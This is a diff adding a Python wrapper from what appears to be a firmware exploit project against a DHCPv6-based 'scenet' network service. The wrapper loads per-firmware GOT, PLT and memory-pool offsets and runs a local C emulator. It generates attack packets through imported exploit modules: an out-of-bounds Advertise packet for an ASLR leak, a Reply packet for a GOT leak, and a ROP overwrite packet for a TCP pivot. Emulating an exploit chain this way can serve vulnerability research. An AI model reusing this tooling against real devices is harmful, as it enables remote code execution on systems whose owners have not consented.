@@ -1,0 +1,118 @@
+#!/usr/bin/env python3
+"""Wrapper that extracts firmware offsets and runs the C emulator."""
+import argparse, json, os, struct, subprocess, sys
+
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+from offsets import SCENET
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument('firmware', help='Firmware version (e.g. 2.00, 4.51, 13.20)')
+    ap.add_argument('-v', '--verbose', action='count', default=0)
+    ap.add_argument('--emu', default=None, help='Path to emu_scenet binary')
+    args = ap.parse_args()
+
+    fw = args.firmware
+    if fw not in SCENET:
+        print(f'Unknown firmware: {fw}')
+        print(f'Available: {", ".join(sorted(SCENET.keys(), key=lambda x: float(x)))}')
+        return 1
+
+    sn = SCENET[fw]
+
+    # Find the emulator binary
+    emu = args.emu
+    if not emu:
+        script_dir = os.path.dirname(os.path.abspath(__file__))
+        candidates = [
+            os.path.join(script_dir, '..', 'emu_scenet'),
+            os.path.join(script_dir, 'emu_scenet'),
+            './emu_scenet',
+        ]
+        for c in candidates:
+            if os.path.isfile(c) and os.access(c, os.X_OK):
+                emu = c
+                break
+        if not emu:
+            print('emu_scenet binary not found. Build with:')
+            print('  gcc -o emu_scenet tools/emu_scenet.c -Wall -O0 -g -Wno-format')
+            return 1
+
+    fw_dir = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))),
+                          'firmware', fw)
+    if not os.path.isdir(fw_dir):
+        print(f'Firmware directory not found: {fw_dir}')
+        return 1
+
+    # Build offset args
+    cmd = [emu, fw_dir]
+    if args.verbose >= 2:
+        cmd.append('-vv')
+    elif args.verbose >= 1:
+        cmd.append('-v')
+
+    # Pass offsets as key=value pairs
+    offset_keys = [
+        'buf_recv', 'data_start', 'timer_mgr', 'session_head',
+        'build_request', 'sendnotif', 'got_memset', 'got_close',
+        'dispatcher', 'pool_start', 'pool_end',
+        'plt_memcpy', 'plt_socketex', 'plt_bind', 'plt_listen',
+        'plt_accept', 'plt_ioctl', 'plt_read', 'plt_usleep',
+        'plt_pthread_create', 'plt_pthread_join', 'plt_pthread_mutex_unlock',
+        'signal_eventloop', 'thread_exit', 'sync_signal',
+    ]
+    for k in offset_keys:
+        if k in sn:
+            v = sn[k]
+            if isinstance(v, int):
+                cmd.append(f'{k}=0x{v:x}')
+
+    # sync_obj_direct may not exist on all FWs
+    if 'sync_obj_direct' in sn:
+        cmd.append(f'sync_obj_direct=0x{sn["sync_obj_direct"]:x}')
+
+    # Generate packet files for the emulator tests
+    try:
+        sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+        from poc import craft_oob_advertise, dhcp6_option, dhcp6_msg, DHCP6_ADVERTISE, DHCP6_REPLY
+        import exploit as expl
+
+        cid = b'\x00\x03\x00\x01' + b'\xde\xad\xbe\xef\xca\xfe'
+        iaid = struct.pack('>I', 0x12345678)
+
+        # oob_advertise for ASLR leak
+        txid = b'\x11\x22\x33'
+        oob_pkt = craft_oob_advertise(txid, cid, iaid)
+        with open(os.path.join(fw_dir, 'oob_advertise.bin'), 'wb') as f:
+            f.write(oob_pkt)
+
+        # exploit Reply for GOT leak
+        expl._load_exploit_offsets(fw)
+        N = 0x800000000
+        LC = 0x900000000
+        LK = 0xA00000000
+        reply_txid = b'\xaa\xbb\xcc'
+        pkt, chunk_off, t2_cb_off, t2_arg_off, _, t2_preserve = \
+            expl.craft_got_leak_direct(N, reply_txid, cid, iaid, msg_type=DHCP6_REPLY)
+        with open(os.path.join(fw_dir, 'exploit_reply.bin'), 'wb') as f:
+            f.write(bytes(pkt))
+
+        # ROP overwrite for TCP pivot
+        try:
+            from rop import set_firmware
+            set_firmware(fw)
+            rop_pkt = expl.craft_rop_overwrite(
+                N, LC, LK, chunk_off, t2_cb_off, t2_arg_off,
+                reply_txid, cid, iaid, timer2_preserve=t2_preserve)
+            with open(os.path.join(fw_dir, 'rop_overwrite.bin'), 'wb') as f:
+                f.write(rop_pkt)
+        except Exception as e2:
+            print(f'Warning: could not generate rop_overwrite.bin: {e2}')
+    except Exception as e:
+        print(f'Warning: could not generate packet files: {e}')
+
+    print(f'Running: {" ".join(cmd[:3])} ... ({len(cmd)-3} offsets)')
+    return subprocess.call(cmd)
+
+if __name__ == '__main__':
+    sys.exit(main() or 0)
